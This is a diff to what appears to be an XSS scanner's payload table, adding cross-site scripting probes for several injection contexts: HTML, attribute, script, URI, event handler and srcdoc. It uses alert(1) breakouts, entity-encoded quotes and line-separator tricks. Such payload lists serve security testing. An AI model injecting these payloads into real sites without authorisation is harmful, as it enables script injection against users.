@@ -95,6 +95,10 @@ CONTEXT_PAYLOADS = {
     "html": [
         '"><svg onload=alert(1)>',
         "'><svg onload=alert(1)>",
+        '<svg onload=alert(1)//',
+        '<img src=x onerror=alert(1)//',
+        '"><svg onload=alert(1)//',
+        "'><img src=x onerror=alert(1)//",
         '"><svg/onload=alert(1)>',
         '"><svg onload=alert()>',
         '"><img src=x onerror=alert(1)>',
@@ -127,6 +131,8 @@ CONTEXT_PAYLOADS = {
         '"><svg onload=alert(1)>',
         '" onmouseover=alert(1) x="',
         '" autofocus onfocus=alert(1) x="',
+        '" style=content-visibility:auto oncontentvisibilityautostatechange=alert(1) x="',
+        "' style=content-visibility:auto oncontentvisibilityautostatechange=alert(1) x='",
         '" autofocus onfocusin=alert(1) x="',
         '" onpointerover=alert(1) x="',
         '" onpointerenter=alert(1) x="',
@@ -177,6 +183,9 @@ CONTEXT_PAYLOADS = {
         '*/alert(1)//',
         '*/alert(1)/*',
         "'*/-alert(1)//",
+        "\nalert(1)//",
+        "\u2028alert(1)//",
+        "\ralert(1)//",
         '</script><svg onload=alert(1)>',
         '</script><script>alert(1)</script>',
         '</script><img src=x onerror=alert(1)>',
@@ -220,6 +229,7 @@ CONTEXT_PAYLOADS = {
     ],
     "uri": [
         'javascript:alert(1)',
+        'data:text/javascript,alert(1)',
         'javascript:alert(document.domain)',
         'jAvAsCrIpt:alert(1)',
         'java\tscript:alert(1)',
@@ -248,6 +258,22 @@ CONTEXT_PAYLOADS = {
         '"><svg onload=alert(1)>',
         '<svg onload=alert(1)>',
     ],
+    "event_handler": [
+        "'-alert(1)-'",
+        "');alert(1)//",
+        '"-alert(1)-"',
+        '");alert(1)//',
+        "&#39;-alert(1)-&#39;",
+        "&#39;);alert(1)//",
+        "&apos;-alert(1)-&apos;",
+        "&#x27;-alert(1)-&#x27;",
+        "&quot;-alert(1)-&quot;",
+        "&#34;);alert(1)//",
+        "1);alert(1)//",
+        "-alert(1)-",
+        '"><svg onload=alert(1)>',
+        "'><svg onload=alert(1)>",
+    ],
     "json_reflection": [
         '</script><svg onload=alert(1)>',
         '"><svg onload=alert(1)>',
@@ -257,12 +283,17 @@ CONTEXT_PAYLOADS = {
     ],
 }
 
+CONTEXT_PAYLOADS["srcdoc"] = [p for p in CONTEXT_PAYLOADS["html"] if p.startswith("<")]
+
+
 CONTEXT_PAYLOAD = {
     "html": '"><svg onload=alert(1)>',
     "attribute": '" onmouseover=alert(1) x="',
     "attribute_unquoted": " onmouseover=alert(1) ",
     "uri": "javascript:alert(1)",
     "script": "';alert(1)//",
+    "event_handler": "'-alert(1)-'",
+    "srcdoc": "<img src=x onerror=alert(1)>",
     "encoded": None,
     "json_reflection": None,
 }
